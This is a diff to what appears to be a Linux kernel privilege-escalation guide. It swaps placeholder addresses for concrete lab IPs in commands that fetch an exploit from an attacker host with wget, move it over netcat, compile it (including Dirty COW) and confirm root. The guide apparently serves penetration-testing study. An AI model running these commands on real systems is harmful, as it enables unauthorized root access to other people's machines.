@@ -113,10 +113,10 @@ searchsploit linux kernel 4.4.0
 
 ```bash
 # From attacker machine to target (if wget/curl is available)
-wget http://<ATTACKER_IP>/kernel_exploit.c -O /tmp/exploit.c
+wget http://172.16.5.200/kernel_exploit.c -O /tmp/exploit.c
 
 # OR transfer via netcat
-# Attacker: nc -q 1 <TARGET_IP> 4444 < exploit.c
+# Attacker: nc -q 1 172.16.5.25 4444 < exploit.c
 # Target: nc -l -p 4444 > /tmp/exploit.c
 ```
 
@@ -259,7 +259,7 @@ KERNEL EXPLOITATION
 |Check OS version|`cat /etc/lsb-release` / `cat /etc/os-release`|
 |Search local exploits|`searchsploit linux kernel <version>`|
 |Check for compiler|`which gcc g++ make`|
-|Transfer exploit|`wget http://<IP>/exploit.c -O /tmp/exploit.c`|
+|Transfer exploit|`wget http://172.16.5.25/exploit.c -O /tmp/exploit.c`|
 |Compile standard exploit|`gcc exploit.c -o exploit && chmod +x exploit`|
 |Compile Dirty COW|`gcc -pthread dirty.c -o dirty -lcrypt`|
 |Verify root access|`whoami` / `id`|
